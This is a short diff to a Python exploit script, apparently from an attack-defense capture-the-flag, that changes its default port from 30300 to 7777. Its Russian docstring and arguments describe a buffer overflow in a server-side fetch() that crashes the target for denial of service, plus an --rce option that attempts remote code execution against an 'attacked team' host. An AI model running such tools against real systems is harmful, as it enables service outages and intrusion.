@@ -10,7 +10,7 @@ fetch() на стороне сервера.
 пишет за границу буфера, процесс падает (SIGSEGV). Надёжный эффект — отказ в
 обслуживании; флаг --rce пытается пройти задокументированный путь RCE.
 
-Использование: ./sploit_5_node2shell.py <host> [--port 30300] [--rce]
+Использование: ./sploit_5_node2shell.py <host> [--port 7777] [--rce]
 """
 from __future__ import annotations
 
@@ -247,7 +247,7 @@ def attempt_rce(host, port, poc_dir):
 def main() -> int:
     parser = argparse.ArgumentParser(description=__doc__)
     parser.add_argument("host", help="IP или домен атакуемой команды")
-    parser.add_argument("--port", type=int, default=30300)
+    parser.add_argument("--port", type=int, default=7777)
     parser.add_argument("--path", default="/api/auth/login")
     parser.add_argument("--rce", action="store_true", help="also attempt RCE via a PoC profile")
     parser.add_argument("--poc-dir", default="/tmp/n2s")
